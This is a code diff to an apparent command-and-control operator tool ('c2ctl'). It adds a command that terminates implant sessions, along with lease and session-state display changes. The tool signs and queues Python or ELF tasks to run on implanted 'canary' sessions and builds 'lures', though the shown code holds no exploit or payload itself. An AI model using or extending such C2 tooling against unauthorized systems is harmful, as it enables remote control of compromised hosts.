@@ -12,6 +12,7 @@
   list                                 registrations, sessions, alerts
   queue <canary> (--py FILE | --elf FILE [--arg A]...) [--sid SID] [--ttl 300] [--timeout 60] [--id ID]
                                        sign a task bound to (canary, live session, expiry, nonce) and queue it
+  terminate <sid>                      end a C2 session; the implant exits on its next poll
   results <canary> [--full]            mirror results to results/c2v2/<canary>/ and print them
   prove <canary> [--wait 600] [--steps abcd]
                                        run the four proofs against the canary's live session, verify each one
@@ -201,7 +202,8 @@ out({"S": "%0512x" % pow(2, s, P)})
 
 def cmd_init(a):
     c = conf()
-    r = rpy(R_INIT, p="%x" % render.MODP2048, conf={"path": c["path"], "gate": GATE, "life": c["life"]})
+    r = rpy(R_INIT, p="%x" % render.MODP2048,
+            conf={"path": c["path"], "gate": GATE, "life": c["life"], "lease": c.get("lease", 600)})
     if c.get("dh_pub") and c["dh_pub"] != r["S"]:
         print("NOTE: server DH key differs from the one in %s -> lures built before must be rebuilt" % os.path.basename(cfile()))
     c["dh_pub"] = r["S"]
@@ -311,13 +313,16 @@ def cmd_list(a):
     now = j["now"]
     print("registrations:")
     for c, r in j["reg"].items():
-        print("  %-34s used %d/%d  until %s%s  sids %s" % (c, r["used"], r["max"], time.strftime("%m-%dT%H:%MZ", time.gmtime(r["na"])),
+        auto = " AUTO" if r.get("auto") else ""
+        print("  %-34s used %d/%d%s  until %s%s  sids %s" % (c, r["used"], r["max"], auto,
+                                                         time.strftime("%m-%dT%H:%MZ", time.gmtime(r["na"])),
                                                          " EXPIRED" if r["na"] < now else "", ",".join(x[:8] for x in r["sids"]) or "-"))
     print("\nsessions:")
     for s in j["sessions"]:
+        state = ("LIVE" if s["end"] > now else "ended") + (" UNLIMITED" if s.get("unlimited") else "")
         print("  %s %-30s hs %s %s tok=%s pid=%s results=%d queued=%d" % (
             s["sid"][:12], s["canary"], time.strftime("%H:%M:%SZ", time.gmtime(s["hs_t"])),
-            "LIVE" if s["end"] > now else "ended", s.get("tok"), s.get("pid"), len(s["results"]), len(s["queued"])))
+            state, s.get("tok"), s.get("pid"), len(s["results"]), len(s["queued"])))
     print("\nalerts (last %d):" % len(j["alerts"]))
     for e in j["alerts"]:
         print("  %s %-16s %-20s %s src=%s" % (e["iso"], e["ev"], e.get("why", ""), e.get("canary", ""), e.get("src")))
@@ -382,6 +387,51 @@ def cmd_queue(a):
     p, sg = signed(d)
     upload(a.canary, s["sid"], [(d["id"], blob(p, sg))])
     print("queued %s (%s, %d B) for session %s of %s" % (d["id"], kind, len(p), s["sid"][:12], a.canary))
+
+
+R_TERM = r'''
+base = os.path.join(V2, "sessions")
+names = sorted(n for n in os.listdir(base) if n.endswith(".json")) if os.path.isdir(base) else []
+matches = [n[:-5] for n in names if n[:-5].startswith(A["sid"])]
+if not matches:
+    out({"ok": False, "error": "session_not_found"}); sys.exit(0)
+if len(matches) != 1:
+    out({"ok": False, "error": "ambiguous_session", "matches": matches[:8]}); sys.exit(0)
+sid = matches[0]
+p = os.path.join(base, sid + ".json")
+try:
+    rec = json.load(open(p))
+except Exception:
+    out({"ok": False, "error": "session_unreadable"}); sys.exit(0)
+now = time.time()
+if rec.get("terminated_at"):
+    out({"ok": True, "sid": sid, "canary": rec.get("canary"), "terminated_at": rec["terminated_at"], "already": True}); sys.exit(0)
+q = os.path.join(V2, "queue", sid)
+os.makedirs(q, exist_ok=True)
+open(os.path.join(q, ".terminate"), "w").close()
+rec["terminated_at"] = round(now, 3)
+rec["terminated_by"] = A.get("by") or "c2ctl"
+rec["end"] = round(now, 3)
+wj(p, rec)
+ev("session_terminated", authed=True, sid=sid, canary=rec.get("canary"), by=rec["terminated_by"], src=rec.get("src"))
+out({"ok": True, "sid": sid, "canary": rec.get("canary"), "terminated_at": rec["terminated_at"], "already": False})
+'''
+
+
+def terminate(sid, by="c2ctl"):
+    return rpy(R_TERM, sid=sid, by=by)
+
+
+def cmd_terminate(a):
+    if not re.fullmatch(r"[0-9a-f]{1,32}", a.sid):
+        die("session id must be 1-32 lowercase hex characters")
+    r = terminate(a.sid, "c2ctl")
+    if not r or not r.get("ok"):
+        die("terminate failed: %s" % ((r or {}).get("error") or "unknown"))
+    if r.get("already"):
+        print("session %s was already terminated" % r["sid"])
+    else:
+        print("terminated session %s of %s; the implant will exit on its next poll" % (r["sid"][:12], r.get("canary") or "unknown"))
 
 
 R_RES = r'''
@@ -860,6 +910,7 @@ def main():
     g = p.add_mutually_exclusive_group(required=True); g.add_argument("--py"); g.add_argument("--elf")
     p.add_argument("--arg", action="append"); p.add_argument("--sid"); p.add_argument("--ttl", type=ttl, default=300)
     p.add_argument("--timeout", type=int, default=60); p.add_argument("--id"); p.set_defaults(f=cmd_queue)
+    p = sp.add_parser("terminate"); p.add_argument("sid"); p.set_defaults(f=cmd_terminate)
     p = sp.add_parser("results"); p.add_argument("canary", type=canary_arg); p.add_argument("--full", action="store_true")
     p.set_defaults(f=cmd_results)
     p = sp.add_parser("prove"); p.add_argument("canary", type=canary_arg); p.add_argument("--wait", type=int, default=600)
